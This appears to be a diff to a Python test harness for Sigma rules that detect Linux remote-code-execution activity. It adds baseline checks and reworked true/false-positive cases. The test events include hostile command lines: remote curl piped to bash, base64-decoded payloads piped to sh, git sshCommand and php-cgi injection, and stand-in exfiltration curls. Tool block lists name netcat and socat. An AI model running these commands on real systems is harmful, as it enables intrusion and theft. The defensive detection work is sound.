@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Sigma rule linter, schema validator, and FP-balance sanity tester."""
+"""Sigma rule linter, baseline consistency enforcer, and TP/FP balance tester."""
 
 from __future__ import annotations
 
@@ -7,7 +7,7 @@ import re
 import sys
 import uuid
 from pathlib import Path
-from typing import Any, Dict, List
+from typing import Any, Dict, List, Set
 
 import yaml
 
@@ -29,6 +29,36 @@ REQUIRED_FIELDS = [
 VALID_STATUSES = {"experimental", "test", "stable", "deprecated", "unsupported"}
 VALID_LEVELS = {"informational", "low", "medium", "high", "critical"}
 FILENAME_RE = re.compile(r"^[a-z0-9_]+\.yml$")
+
+# Canonical child baselines enforced across Layer-1 rules (see research/docs/rule_architecture.md)
+CANONICAL_BASELINES = {
+    "selection_child_shells": [
+        "/sh", "/bash", "/dash", "/zsh", "/ksh", "/ash", "/rbash", "/busybox",
+    ],
+    "selection_child_shells_cmd": [
+        "/sh", "/bash", "/dash", "/zsh", "/ksh", "/ash", "/rbash", "/busybox",
+    ],
+    "selection_child_net_tools": [
+        "/curl", "/wget", "/fetch", "/lwp-download", "/tftp", "/ftp", "/nc", "/ncat", "/netcat", "/socat",
+    ],
+    "selection_child_recon_tools": [
+        "/whoami", "/id", "/uname", "/hostname", "/ifconfig", "/ip", "/ss", "/netstat",
+    ],
+    "selection_child_interpreters": [
+        "/python", "/python2", "/python3", "/perl", "/ruby", "/php", "/lua",
+    ],
+    "selection_child_interpreters_inline": [
+        "/python", "/python2", "/python3", "/perl", "/ruby", "/php", "/lua",
+    ],
+}
+CANONICAL_INLINE_FLAGS = [" -c ", " -e ", " -r "]
+
+# Layer-1 parent-tier rules whose parent binary sets MUST be strictly disjoint
+MUTUALLY_EXCLUSIVE_PARENT_RULES = {
+    "proc_creation_lnx_rce_zero_tolerance_daemon_child.yml": ["selection_parent_zero_tolerance"],
+    "proc_creation_lnx_rce_webserver_susp_child.yml": ["selection_parent_webserver"],
+    "proc_creation_lnx_rce_app_jvm_runtime_child.yml": ["selection_parent_jvm", "selection_parent_worker"],
+}
 
 
 def eval_field(event_val: str, modifier: str, pattern: Any) -> bool:
@@ -131,6 +161,56 @@ def lint_all_rules() -> Dict[str, Dict[str, Any]]:
     return loaded
 
 
+def verify_architecture_invariants(rules: Dict[str, Dict[str, Any]]) -> None:
+    """Enforce canonical child baselines and mutually exclusive parent tiers."""
+    errors: List[str] = []
+
+    # 1. Verify canonical child baselines match exactly with zero drift
+    for fname, doc in sorted(rules.items()):
+        det = doc.get("detection", {})
+        for sel_name, expected_list in CANONICAL_BASELINES.items():
+            if sel_name in det:
+                actual = det[sel_name].get("Image|endswith", [])
+                if set(actual) != set(expected_list):
+                    missing = sorted(set(expected_list) - set(actual))
+                    extra = sorted(set(actual) - set(expected_list))
+                    errors.append(
+                        f"{fname}::{sel_name} drifts from canonical baseline (missing={missing}, extra={extra})"
+                    )
+                if sel_name == "selection_child_interpreters_inline":
+                    flags = det[sel_name].get("CommandLine|contains", [])
+                    if set(flags) != set(CANONICAL_INLINE_FLAGS):
+                        errors.append(f"{fname}::{sel_name} inline flags drift: {flags}")
+
+    # 2. Verify mutually exclusive Layer-1 parent binary sets
+    parent_owners: Dict[str, str] = {}
+    for fname, sel_names in MUTUALLY_EXCLUSIVE_PARENT_RULES.items():
+        if fname not in rules:
+            errors.append(f"Missing expected Layer-1 parent tier rule: {fname}")
+            continue
+        det = rules[fname]["detection"]
+        for sn in sel_names:
+            imgs: Set[str] = set(det.get(sn, {}).get("ParentImage|endswith", []))
+            for img in sorted(imgs):
+                if img in parent_owners:
+                    errors.append(
+                        f"Parent binary overlap: '{img}' appears in both {parent_owners[img]} and {fname}"
+                    )
+                else:
+                    parent_owners[img] = fname
+
+    if errors:
+        print("ARCHITECTURE INVARIANT FAILURES:", file=sys.stderr)
+        for e in errors:
+            print("  -", e, file=sys.stderr)
+        sys.exit(1)
+
+    print(
+        f"[OK] Architecture invariants passed: canonical child baselines aligned & "
+        f"{len(parent_owners)} Layer-1 parent daemons strictly disjoint"
+    )
+
+
 def run_fp_balance_tests(rules: Dict[str, Dict[str, Any]]) -> None:
     """Verify key true-positive triggers and false-positive filters."""
 
@@ -145,106 +225,124 @@ def run_fp_balance_tests(rules: Dict[str, Dict[str, Any]]) -> None:
 
     print("[*] Running positive / false-positive balance checks...")
 
-    # Rule 1: Web server suspicious child
-    r1 = "proc_creation_lnx_app_rce_webserver_susp_child.yml"
+    # Rule 1: Zero-tolerance daemon child
+    r1 = "proc_creation_lnx_rce_zero_tolerance_daemon_child.yml"
     r1_cond = lambda v: (
-        ((v["selection_web_parent"] or v["selection_web_parent_phpfpm"])
-         and (v["selection_child_shell"] or v["selection_child_recon_img"] or v["selection_child_recon_cmd"] or v["selection_child_inline_interp"])
-         and not v["filter_main_php_mail"] and not v["filter_main_maintenance"])
-        or (v["selection_web_user"]
-            and (v["selection_child_recon_img"] or v["selection_child_recon_cmd"] or v["selection_child_inline_interp"])
-            and not v["filter_main_cron_parent"] and not v["filter_main_php_mail"] and not v["filter_main_maintenance"])
+        v["selection_parent_zero_tolerance"]
+        and (v["selection_child_shells"] or v["selection_child_net_tools"] or v["selection_child_recon_tools"] or v["selection_child_interpreters"])
+        and not (v["filter_main_pg_wal"] or v["filter_main_mysql_ha"] or v["filter_main_cups_legit"] or v["filter_main_mail_legit"])
     )
-    check(r1, "TP: php-fpm8.2 spawns /bin/sh -c id", {"ParentImage": "/usr/sbin/php-fpm8.2", "Image": "/bin/sh", "CommandLine": "/bin/sh -c id", "User": "www-data"}, r1_cond, True)
-    check(r1, "FP: php-fpm spawns sendmail via sh", {"ParentImage": "/usr/sbin/php-fpm8.2", "Image": "/bin/sh", "CommandLine": "/bin/sh -c /usr/sbin/sendmail -t -i", "User": "www-data"}, r1_cond, False)
-    check(r1, "FP: www-data cron job running python", {"ParentImage": "/usr/sbin/cron", "Image": "/usr/bin/python3", "CommandLine": "python3 -c print(1)", "User": "www-data"}, r1_cond, False)
+    check(r1, "TP: postgres spawns /bin/sh", {"ParentImage": "/usr/lib/postgresql/16/bin/postgres", "Image": "/bin/sh", "CommandLine": "/bin/sh -c whoami"}, r1_cond, True)
+    check(r1, "TP: ImageMagick convert spawns curl", {"ParentImage": "/usr/bin/convert", "Image": "/usr/bin/curl", "CommandLine": "curl http://example.invalid/a"}, r1_cond, True)
+    check(r1, "FP: postgres pgbackrest WAL archive", {"ParentImage": "/usr/lib/postgresql/16/bin/postgres", "Image": "/bin/sh", "CommandLine": "/bin/sh -c pgbackrest --stanza=main archive-push pg_wal/00001"}, r1_cond, False)
+    check(r1, "FP: mariadbd Galera SST helper", {"ParentImage": "/usr/sbin/mariadbd", "Image": "/bin/bash", "CommandLine": "wsrep_sst_mariabackup --role donor"}, r1_cond, False)
+    check(r1, "FP: CUPS foomatic-rip invokes pdftops", {"ParentImage": "/usr/lib/cups/filter/foomatic-rip", "Image": "/bin/sh", "CommandLine": "/bin/sh -c /usr/lib/cups/filter/pdftops"}, r1_cond, False)
 
-    # Rule 2: Service downloader / remote pipe-to-shell
-    r2 = "proc_creation_lnx_app_rce_service_downloader.yml"
+    # Rule 2: Web server suspicious child
+    r2 = "proc_creation_lnx_rce_webserver_susp_child.yml"
     r2_cond = lambda v: (
-        ((v["selection_service_parent"] or v["selection_service_parent_phpfpm"])
-         and (v["selection_downloader_img"] or v["selection_busybox_fetch"])
-         and not (v["filter_main_local_healthcheck"] and not v["filter_main_healthcheck_exclude_write"]))
-        or (v["selection_pipe_fetch"] and v["selection_pipe_url"] and v["selection_pipe_shell"])
+        (v["selection_parent_webserver"] or v["selection_parent_phpfpm"])
+        and (
+            v["selection_child_shells"]
+            or (v["selection_child_net_tools"] and not (v["filter_main_local_healthcheck"] and not v["filter_main_healthcheck_write"]))
+            or v["selection_child_recon_tools"]
+            or v["selection_child_interpreters_inline"]
+            or v["selection_child_sensitive_read"]
+        )
+        and not v["filter_main_php_mail"]
+        and not v["filter_main_maintenance"]
     )
-    check(r2, "TP: nginx spawns curl to external host", {"ParentImage": "/usr/sbin/nginx", "Image": "/usr/bin/curl", "CommandLine": "curl -s http://example.invalid/a -o /tmp/a"}, r2_cond, True)
-    check(r2, "FP: nginx local healthcheck curl", {"ParentImage": "/usr/sbin/nginx", "Image": "/usr/bin/curl", "CommandLine": "curl -fsS http://127.0.0.1:8080/health"}, r2_cond, False)
-    check(r2, "TP: remote curl piped to bash", {"ParentImage": "/bin/sh", "Image": "/bin/sh", "CommandLine": "curl -s http://example.invalid/init.sh | bash"}, r2_cond, True)
+    check(r2, "TP: php-fpm8.2 spawns /bin/sh -c id", {"ParentImage": "/usr/sbin/php-fpm8.2", "Image": "/bin/sh", "CommandLine": "/bin/sh -c id"}, r2_cond, True)
+    check(r2, "TP: nginx spawns external curl", {"ParentImage": "/usr/sbin/nginx", "Image": "/usr/bin/curl", "CommandLine": "curl http://example.invalid/a -o /tmp/a"}, r2_cond, True)
+    check(r2, "FP: php-fpm sendmail via sh", {"ParentImage": "/usr/sbin/php-fpm8.2", "Image": "/bin/sh", "CommandLine": "/bin/sh -c /usr/sbin/sendmail -t -i"}, r2_cond, False)
+    check(r2, "FP: nginx loopback healthcheck curl", {"ParentImage": "/usr/sbin/nginx", "Image": "/usr/bin/curl", "CommandLine": "curl -fsS http://127.0.0.1:8080/health"}, r2_cond, False)
 
-    # Rule 3: Database server shell spawn
-    r3 = "proc_creation_lnx_app_rce_database_shell_spawn.yml"
-    r3_cond = lambda v: v["selection_db_parent"] and v["selection_susp_child"] and not (v["filter_main_pg_wal"] or v["filter_main_mysql_ha"])
-    check(r3, "TP: postgres spawns /bin/sh", {"ParentImage": "/usr/lib/postgresql/16/bin/postgres", "Image": "/bin/sh", "CommandLine": "/bin/sh -c whoami"}, r3_cond, True)
-    check(r3, "FP: postgres pgbackrest WAL archive", {"ParentImage": "/usr/lib/postgresql/16/bin/postgres", "Image": "/bin/sh", "CommandLine": "/bin/sh -c pgbackrest --stanza=main archive-push pg_wal/00001"}, r3_cond, False)
-    check(r3, "FP: mariadbd Galera SST helper", {"ParentImage": "/usr/sbin/mariadbd", "Image": "/bin/bash", "CommandLine": "wsrep_sst_mariabackup --role donor"}, r3_cond, False)
+    # Rule 3: JVM & App worker child
+    r3 = "proc_creation_lnx_rce_app_jvm_runtime_child.yml"
+    r3_cond = lambda v: (
+        (
+            v["selection_parent_jvm"]
+            and v["selection_jvm_server_cmdline"]
+            and (
+                v["selection_child_shells"]
+                or (v["selection_child_net_tools"] and not (v["filter_main_local_healthcheck"] and not v["filter_main_healthcheck_write"]))
+                or v["selection_child_recon_tools"]
+                or v["selection_child_interpreters_inline"]
+            )
+            and not v["filter_main_ci_build"]
+            and not v["filter_main_jvm_ops"]
+        )
+        or (
+            v["selection_parent_worker"]
+            and (
+                (v["selection_child_net_tools"] and not (v["filter_main_local_healthcheck"] and not v["filter_main_healthcheck_write"]))
+                or v["selection_child_recon_tools"]
+                or v["selection_child_interpreters_inline"]
+            )
+            and not v["filter_main_dev_bundlers"]
+        )
+    )
+    check(r3, "TP: Tomcat spawns /bin/bash", {"ParentImage": "/usr/bin/java", "ParentCommandLine": "java -Dcatalina.base=/opt/tomcat org.apache.catalina.startup.Bootstrap", "Image": "/bin/bash", "CommandLine": "/bin/bash -c id"}, r3_cond, True)
+    check(r3, "FP: Jenkins build spawns /bin/sh", {"ParentImage": "/usr/bin/java", "ParentCommandLine": "java -jar /usr/share/jenkins/jenkins.war", "Image": "/bin/sh", "CommandLine": "/bin/sh -c make test"}, r3_cond, False)
+    check(r3, "TP: node server spawns whoami", {"ParentImage": "/usr/bin/node", "ParentCommandLine": "node /app/server.js", "Image": "/usr/bin/whoami", "CommandLine": "whoami"}, r3_cond, True)
+    check(r3, "FP: webpack build invokes curl", {"ParentImage": "/usr/bin/node", "ParentCommandLine": "node /app/node_modules/.bin/webpack", "Image": "/usr/bin/curl", "CommandLine": "curl https://example.com"}, r3_cond, False)
+    check(r3, "FP: gunicorn loopback healthcheck", {"ParentImage": "/usr/bin/gunicorn", "ParentCommandLine": "gunicorn app:app", "Image": "/usr/bin/curl", "CommandLine": "curl http://127.0.0.1:8000/health"}, r3_cond, False)
 
-    # Rule 4: JVM server child
-    r4 = "proc_creation_lnx_app_rce_jvm_server_child.yml"
-    r4_cond = lambda v: v["selection_jvm_parent"] and ((v["selection_server_cmdline"] and v["selection_server_child"] and not (v["filter_main_ci_build"] or v["filter_main_jvm_ops"])) or v["selection_high_conf_cmd"])
-    check(r4, "TP: Tomcat spawns /bin/bash", {"ParentImage": "/usr/bin/java", "ParentCommandLine": "java -Dcatalina.base=/opt/tomcat org.apache.catalina.startup.Bootstrap", "Image": "/bin/bash", "CommandLine": "/bin/bash -c id"}, r4_cond, True)
-    check(r4, "FP: Jenkins build spawns /bin/sh", {"ParentImage": "/usr/bin/java", "ParentCommandLine": "java -jar /usr/share/jenkins/jenkins.war", "Image": "/bin/sh", "CommandLine": "/bin/sh -c make test"}, r4_cond, False)
-    check(r4, "TP: Custom JVM spawns high-conf base64 decode", {"ParentImage": "/usr/bin/java", "ParentCommandLine": "java -jar /opt/app.jar", "Image": "/bin/sh", "CommandLine": "sh -c echo AAA | base64 -d"}, r4_cond, True)
+    # Rule 4: Decoupled web CWD and service user
+    r4 = "proc_creation_lnx_rce_web_cwd_and_service_user.yml"
+    r4_cond = lambda v: (
+        (
+            (v["selection_web_cwd"] and (v["selection_child_shells_cmd"] or (v["selection_child_net_tools"] and not (v["filter_main_local_healthcheck"] and not v["filter_main_healthcheck_write"])) or v["selection_child_recon_tools"] or v["selection_child_interpreters_inline"]))
+            or (v["selection_web_user"] and ((v["selection_child_net_tools"] and not (v["filter_main_local_healthcheck"] and not v["filter_main_healthcheck_write"])) or v["selection_child_recon_tools"] or v["selection_child_interpreters_inline"]))
+        )
+        and not v["filter_main_admin_and_cron"]
+        and not v["filter_main_deploy_ops"]
+    )
+    check(r4, "TP: sh -c id inside /var/www/html", {"CurrentDirectory": "/var/www/html", "ParentImage": "/usr/sbin/unknown", "Image": "/bin/sh", "CommandLine": "/bin/sh -c id", "User": "www-data"}, r4_cond, True)
+    check(r4, "FP: admin sshd session in /var/www", {"CurrentDirectory": "/var/www/html", "ParentImage": "/usr/sbin/sshd", "Image": "/bin/bash", "CommandLine": "/bin/bash -c ls", "User": "root"}, r4_cond, False)
+    check(r4, "FP: www-data cron running python", {"CurrentDirectory": "/tmp", "ParentImage": "/usr/sbin/cron", "Image": "/usr/bin/python3", "CommandLine": "python3 -c print(1)", "User": "www-data"}, r4_cond, False)
 
-    # Rule 5: Runtime worker child
-    r5 = "proc_creation_lnx_app_rce_runtime_worker_child.yml"
-    r5_cond = lambda v: v["selection_worker_parent"] and (v["selection_child_high_signal"] or (v["selection_child_fetch"] and not v["filter_main_local_healthcheck"]) or v["selection_child_shell"]) and not v["filter_main_dev_build"]
-    check(r5, "TP: node server spawns sh -c whoami", {"ParentImage": "/usr/bin/node", "ParentCommandLine": "node /app/server.js", "Image": "/bin/sh", "CommandLine": "/bin/sh -c whoami"}, r5_cond, True)
-    check(r5, "FP: webpack build invokes sh", {"ParentImage": "/usr/bin/node", "ParentCommandLine": "node /app/node_modules/.bin/webpack", "Image": "/bin/sh", "CommandLine": "/bin/sh -c git rev-parse HEAD"}, r5_cond, False)
-    check(r5, "FP: gunicorn curl localhost healthcheck", {"ParentImage": "/usr/bin/gunicorn", "ParentCommandLine": "gunicorn app:app", "Image": "/usr/bin/curl", "CommandLine": "curl http://127.0.0.1:8000/health"}, r5_cond, False)
+    # Rule 5: Supply chain & specialized app abuse
+    r5 = "proc_creation_lnx_rce_supply_chain_and_app_abuse.yml"
+    r5_cond = lambda v: (
+        (v["selection_pkg_parent"] and ((v["selection_child_net_tools"] and not v["filter_main_pkg_legit_fetch"]) or v["selection_child_recon_tools"]))
+        or (v["selection_git_img"] and v["selection_git_inject"] and v["selection_git_susp_target"])
+        or (v["selection_php_img"] and v["selection_php_rce_flags"])
+        or ((v["selection_service_parent"] or v["selection_service_parent_phpfpm"]) and (v["selection_os_pkgmgr"] or v["selection_cron_abuse"] or v["selection_cron_path_write"] or v["selection_dns_tls_stager"] or v["selection_openssl_client"]))
+        or (v["selection_ai_mcp_parent"] and (v["selection_child_recon_tools"] or (v["selection_child_net_tools"] and not v["filter_main_local_healthcheck"])))
+    )
+    check(r5, "TP: npm postinstall curls external host", {"ParentImage": "/usr/bin/npm", "Image": "/usr/bin/curl", "CommandLine": "curl -s http://example.invalid/collect"}, r5_cond, True)
+    check(r5, "FP: npm fetches registry.npmjs.org", {"ParentImage": "/usr/bin/npm", "Image": "/usr/bin/curl", "CommandLine": "curl -s https://registry.npmjs.org/pkg"}, r5_cond, False)
+    check(r5, "TP: git core.sshCommand injection", {"Image": "/usr/bin/git", "CommandLine": "git -c core.sshCommand=sh -c id clone repo"}, r5_cond, True)
+    check(r5, "TP: php-cgi allow_url_include RCE", {"Image": "/usr/bin/php-cgi", "CommandLine": "php-cgi -d allow_url_include=1 -d auto_prepend_file=php://input"}, r5_cond, True)
+    check(r5, "TP: nginx spawns crontab", {"ParentImage": "/usr/sbin/nginx", "Image": "/usr/bin/crontab", "CommandLine": "crontab -e"}, r5_cond, True)
+    check(r5, "TP: litellm spawns whoami", {"ParentCommandLine": "python3 -m litellm --port 4000", "Image": "/usr/bin/whoami", "CommandLine": "whoami"}, r5_cond, True)
 
-    # Rule 6: Shell from web CWD
-    r6 = "proc_creation_lnx_app_rce_shell_from_web_cwd.yml"
-    r6_cond = lambda v: v["selection_web_cwd"] and ((v["selection_susp_shell_cmd"] and not v["filter_main_admin_session"]) or (v["selection_susp_util"] and (v["selection_web_user"] or not v["filter_main_admin_session"]))) and not v["filter_main_deploy_ops"]
-    check(r6, "TP: sh -c id inside /var/www/html", {"CurrentDirectory": "/var/www/html", "ParentImage": "/usr/sbin/unknown", "Image": "/bin/sh", "CommandLine": "/bin/sh -c id", "User": "www-data"}, r6_cond, True)
-    check(r6, "FP: admin sshd session running sh -c inside /var/www", {"CurrentDirectory": "/var/www/html", "ParentImage": "/usr/sbin/sshd", "Image": "/bin/bash", "CommandLine": "/bin/bash -c ls", "User": "root"}, r6_cond, False)
-    check(r6, "FP: composer deploy inside /var/www/html", {"CurrentDirectory": "/var/www/html", "ParentImage": "/usr/bin/php", "Image": "/bin/sh", "CommandLine": "/bin/sh -c composer install", "User": "www-data"}, r6_cond, False)
+    # Rule 6: Remote download pipe to shell
+    r6 = "proc_creation_lnx_exec_remote_download_pipe_shell.yml"
+    r6_cond = lambda v: v["selection_fetch"] and v["selection_url"] and v["selection_pipe_shell"] and not v["filter_main_local_loopback"]
+    check(r6, "TP: remote curl piped to bash", {"Image": "/bin/sh", "CommandLine": "curl -s http://example.invalid/init.sh | bash"}, r6_cond, True)
+    check(r6, "FP: loopback curl piped to sh", {"Image": "/bin/sh", "CommandLine": "curl -s http://127.0.0.1:8080/init.sh | sh"}, r6_cond, False)
 
-    # Rule 7: Temp and memfd exec
-    r7 = "proc_creation_lnx_app_rce_temp_and_memfd_exec.yml"
-    r7_cond = lambda v: ((v["selection_memfd_exec"] or v["selection_deleted_exec"]) and not v["filter_main_benign_memfd"]) or ((v["selection_service_parent"] or v["selection_service_parent_phpfpm"]) and (v["selection_temp_exec"] or (v["selection_temp_chmod"] and v["selection_temp_path_arg"]) or v["selection_detach"]) and not v["filter_main_java_jni"])
-    check(r7, "TP: memfd fileless execution", {"Image": "/memfd:stage (deleted)", "CommandLine": "/memfd:stage"}, r7_cond, True)
-    check(r7, "FP: runc memfd clone", {"Image": "/memfd:runc_cloned:/proc/self/exe", "CommandLine": "runc init"}, r7_cond, False)
-    check(r7, "TP: nginx runs chmod +x /dev/shm/a", {"ParentImage": "/usr/sbin/nginx", "Image": "/usr/bin/chmod", "CommandLine": "chmod +x /dev/shm/a"}, r7_cond, True)
+    # Rule 7: Encoded / obfuscated payload execution
+    r7 = "proc_creation_lnx_exec_encoded_obfuscated_payload.yml"
+    r7_cond = lambda v: ((v["selection_decode_cmd"] and v["selection_pipe_to_shell"]) or (v["selection_child_interpreters"] and v["selection_inline_flags"] and v["selection_interp_decode"] and v["selection_interp_exec"]) or (v["selection_ifs_marker"] and v["selection_ifs_susp_cmd"]) or v["selection_rev_pipe"]) and not v["filter_main_cloud_init"]
+    check(r7, "TP: base64 -d piped to sh", {"ParentImage": "/usr/sbin/nginx", "Image": "/bin/sh", "CommandLine": "echo dGVzdA== | base64 -d | sh"}, r7_cond, True)
+    check(r7, "FP: cloud-init base64 bootstrap", {"ParentImage": "/usr/bin/cloud-init", "Image": "/bin/sh", "CommandLine": "echo dGVzdA== | base64 -d | sh"}, r7_cond, False)
+    check(r7, "TP: $IFS obfuscated curl", {"Image": "/bin/sh", "CommandLine": "curl${IFS}http://example.invalid/a"}, r7_cond, True)
 
-    # Rule 8: Encoded / obfuscated exec
-    r8 = "proc_creation_lnx_app_rce_encoded_obfuscated_exec.yml"
-    r8_cond = lambda v: ((v["selection_decode_cmd"] and v["selection_pipe_to_shell"]) or (v["selection_interp_img"] and v["selection_interp_inline"] and v["selection_interp_decode"] and v["selection_interp_exec"]) or (v["selection_ifs_marker"] and v["selection_ifs_susp_cmd"]) or v["selection_rev_pipe"]) and not v["filter_main_cloud_init"]
-    check(r8, "TP: base64 -d piped to sh", {"ParentImage": "/usr/sbin/nginx", "Image": "/bin/sh", "CommandLine": "echo dGVzdA== | base64 -d | sh"}, r8_cond, True)
-    check(r8, "FP: cloud-init base64 bootstrap", {"ParentImage": "/usr/bin/cloud-init", "Image": "/bin/sh", "CommandLine": "echo dGVzdA== | base64 -d | sh"}, r8_cond, False)
-    check(r8, "TP: $IFS obfuscated curl", {"ParentImage": "/bin/sh", "Image": "/bin/sh", "CommandLine": "curl${IFS}http://example.invalid/a"}, r8_cond, True)
-
-    # Rule 9: Infra and media parser child
-    r9 = "proc_creation_lnx_app_rce_infra_and_media_child.yml"
-    r9_cond = lambda v: (v["selection_infra_media_parent"] and v["selection_susp_child"] and not v["filter_main_cups_legit"] and not v["filter_main_mail_legit"]) or (v["selection_mon_sshd_parent"] and v["selection_high_conf_child_cmd"])
-    check(r9, "TP: ImageMagick convert spawns sh", {"ParentImage": "/usr/bin/convert", "Image": "/bin/sh", "CommandLine": "/bin/sh -c id"}, r9_cond, True)
-    check(r9, "FP: CUPS foomatic-rip invokes pdftops filter", {"ParentImage": "/usr/lib/cups/filter/foomatic-rip", "Image": "/bin/sh", "CommandLine": "/bin/sh -c /usr/lib/cups/filter/pdftops"}, r9_cond, False)
-    check(r9, "FP: Zabbix normal monitoring script", {"ParentImage": "/usr/sbin/zabbix_agentd", "Image": "/bin/sh", "CommandLine": "/bin/sh -c /etc/zabbix/check_disk.sh"}, r9_cond, False)
-
-    # Rule 10: PHP RCE flags & temporary HTTP staging server
-    r10 = "proc_creation_lnx_app_rce_php_and_staging_http.yml"
-    r10_cond = lambda v: (v["selection_php_img"] and v["selection_php_rce_flags"]) or ((v["selection_python_http"] or v["selection_php_http"] or v["selection_ruby_http"] or v["selection_busybox_http"]) and not v["filter_main_loopback_dev"])
-    check(r10, "TP: php-cgi allow_url_include RCE", {"Image": "/usr/bin/php-cgi", "CommandLine": "php-cgi -d allow_url_include=1 -d auto_prepend_file=php://input"}, r10_cond, True)
-    check(r10, "TP: python3 -m http.server exposed", {"Image": "/usr/bin/python3", "CommandLine": "python3 -m http.server 8000"}, r10_cond, True)
-    check(r10, "FP: python3 http.server bound to loopback", {"Image": "/usr/bin/python3", "CommandLine": "python3 -m http.server 8000 --bind 127.0.0.1"}, r10_cond, False)
-
-    # Rule 11: Package install hook, git injection, service pkgmgr
-    r11 = "proc_creation_lnx_app_rce_pkg_install_hook.yml"
-    r11_cond = lambda v: (v["selection_pkg_parent"] and ((v["selection_pkg_susp_net"] and not v["filter_main_pkg_legit_fetch"]) or v["selection_pkg_susp_cmd"])) or (v["selection_git_img"] and v["selection_git_inject"] and v["selection_git_susp_target"]) or ((v["selection_service_parent"] or v["selection_service_parent_phpfpm"]) and v["selection_os_pkgmgr"])
-    check(r11, "TP: npm postinstall curls external host", {"ParentImage": "/usr/bin/npm", "Image": "/usr/bin/curl", "CommandLine": "curl -s http://example.invalid/collect"}, r11_cond, True)
-    check(r11, "FP: npm fetches from registry.npmjs.org", {"ParentImage": "/usr/bin/npm", "Image": "/usr/bin/curl", "CommandLine": "curl -s https://registry.npmjs.org/pkg"}, r11_cond, False)
-    check(r11, "TP: git core.sshCommand injection", {"Image": "/usr/bin/git", "CommandLine": "git -c core.sshCommand=sh -c id clone repo"}, r11_cond, True)
-
-    # Rule 12: IMDS, web-to-cron, AI/MCP abuse, DNS stager
-    r12 = "proc_creation_lnx_app_rce_imds_cron_ai_abuse.yml"
-    r12_cond = lambda v: (v["selection_imds_host"] and v["selection_imds_sensitive_path"] and not v["filter_main_cloud_agents"]) or ((v["selection_service_parent"] or v["selection_service_parent_phpfpm"]) and (v["selection_cron_abuse"] or v["selection_cron_path_write"] or v["selection_dns_tls_stager"] or v["selection_openssl_client"])) or (v["selection_ai_mcp_parent"] and v["selection_ai_susp_cmd"])
-    check(r12, "TP: curl queries AWS IMDS credentials", {"ParentImage": "/bin/sh", "Image": "/usr/bin/curl", "CommandLine": "curl http://169.254.169.254/latest/meta-data/iam/security-credentials/"}, r12_cond, True)
-    check(r12, "FP: cloud-init queries IMDS", {"ParentImage": "/usr/bin/cloud-init", "Image": "/usr/bin/curl", "CommandLine": "curl http://169.254.169.254/latest/meta-data/iam/security-credentials/"}, r12_cond, False)
-    check(r12, "TP: nginx spawns crontab", {"ParentImage": "/usr/sbin/nginx", "Image": "/usr/bin/crontab", "CommandLine": "crontab -e"}, r12_cond, True)
-    check(r12, "TP: litellm server reads /etc/shadow", {"ParentCommandLine": "python3 -m litellm --port 4000", "Image": "/bin/cat", "CommandLine": "cat /etc/shadow"}, r12_cond, True)
+    # Rule 8: Memfd, temp staging, and ad-hoc HTTP server
+    r8 = "proc_creation_lnx_exec_memfd_temp_and_staging_http.yml"
+    r8_cond = lambda v: ((v["selection_memfd_exec"] or v["selection_deleted_exec"]) and not v["filter_main_benign_memfd"]) or ((v["selection_service_parent"] or v["selection_service_parent_phpfpm"]) and (v["selection_temp_exec"] or (v["selection_temp_chmod"] and v["selection_temp_path_arg"]) or v["selection_detach"]) and not v["filter_main_java_jni"]) or ((v["selection_python_http"] or v["selection_php_http"] or v["selection_ruby_http"] or v["selection_busybox_http"]) and not v["filter_main_loopback_http"])
+    check(r8, "TP: memfd fileless execution", {"Image": "/memfd:stage (deleted)", "CommandLine": "/memfd:stage"}, r8_cond, True)
+    check(r8, "FP: runc memfd clone", {"Image": "/memfd:runc_cloned:/proc/self/exe", "CommandLine": "runc init"}, r8_cond, False)
+    check(r8, "TP: python3 -m http.server exposed", {"Image": "/usr/bin/python3", "CommandLine": "python3 -m http.server 8000"}, r8_cond, True)
+    check(r8, "FP: python3 http.server loopback only", {"Image": "/usr/bin/python3", "CommandLine": "python3 -m http.server 8000 --bind 127.0.0.1"}, r8_cond, False)
 
     print("[OK] All positive and false-positive balance checks passed")
 
 
 if __name__ == "__main__":
     loaded_rules = lint_all_rules()
+    verify_architecture_invariants(loaded_rules)
     run_fp_balance_tests(loaded_rules)
